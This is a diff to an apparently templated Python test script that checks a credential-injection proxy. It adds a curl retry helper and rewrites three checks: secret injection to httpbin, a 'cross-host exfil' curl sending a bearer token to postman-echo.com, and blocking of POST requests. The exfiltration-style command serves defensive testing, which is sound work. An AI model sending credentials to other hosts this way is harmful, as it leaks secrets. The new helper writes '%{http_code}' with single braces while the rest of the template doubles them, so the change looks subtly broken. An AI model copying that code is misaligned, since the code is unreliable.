@@ -268,12 +268,18 @@ checks = [
     }}
 ]
 
+def run_curl(args):
+    p = None
+    for _ in range(3):
+        p = subprocess.run(["/usr/bin/curl", "-sS", "-m", "12", "-w", "\\nHTTP_CODE:%{http_code}"] + args, capture_output=True, text=True)
+        _, _, code = p.stdout.rpartition("\\nHTTP_CODE:")
+        if code.strip() and code.strip() != "000":
+            return p
+        import time; time.sleep(0.7)
+    return p
+
 # 1. Authorized endpoint receives real secret injected out-of-band
-p_ok = subprocess.run(
-    ["/usr/bin/curl", "-sS", "-m", "12", "-w", "\\nHTTP_CODE:%{{http_code}}",
-     "-H", f"Authorization: Bearer {{env_val}}", "https://httpbin.org/headers"],
-    capture_output=True, text=True,
-)
+p_ok = run_curl(["-H", f"Authorization: Bearer {{env_val}}", "https://httpbin.org/headers"])
 body_ok, _, code_ok = p_ok.stdout.rpartition("\\nHTTP_CODE:")
 injected = (code_ok.strip() == "200" and secret_plain in body_ok)
 checks.append({{
@@ -286,11 +292,7 @@ checks.append({{
 }})
 
 # 2. Cross-host exfil of placeholder to an ALLOWED second host fails closed (403 credential_endpoint_mismatch)
-p_ex = subprocess.run(
-    ["/usr/bin/curl", "-sS", "-m", "12", "-w", "\\nHTTP_CODE:%{{http_code}}",
-     "-H", f"Authorization: Bearer {{env_val}}", "https://postman-echo.com/headers"],
-    capture_output=True, text=True,
-)
+p_ex = run_curl(["-H", f"Authorization: Bearer {{env_val}}", "https://postman-echo.com/headers"])
 body_ex, _, code_ex = p_ex.stdout.rpartition("\\nHTTP_CODE:")
 mismatch_blocked = (code_ex.strip() == "403" and "credential_endpoint_mismatch" in body_ex)
 checks.append({{
@@ -303,11 +305,7 @@ checks.append({{
 }})
 
 # 3. L7 read-only blocks POST on the same provider endpoint
-p_post = subprocess.run(
-    ["/usr/bin/curl", "-sS", "-m", "10", "-X", "POST", "-d", "{{}}", "-w", "\\nHTTP_CODE:%{{http_code}}",
-     "-H", f"Authorization: Bearer {{env_val}}", "https://httpbin.org/post"],
-    capture_output=True, text=True,
-)
+p_post = run_curl(["-X", "POST", "-d", "{{}}", "-H", f"Authorization: Bearer {{env_val}}", "https://httpbin.org/post"])
 body_p, _, code_p = p_post.stdout.rpartition("\\nHTTP_CODE:")
 post_blocked = (code_p.strip() == "403")
 checks.append({{
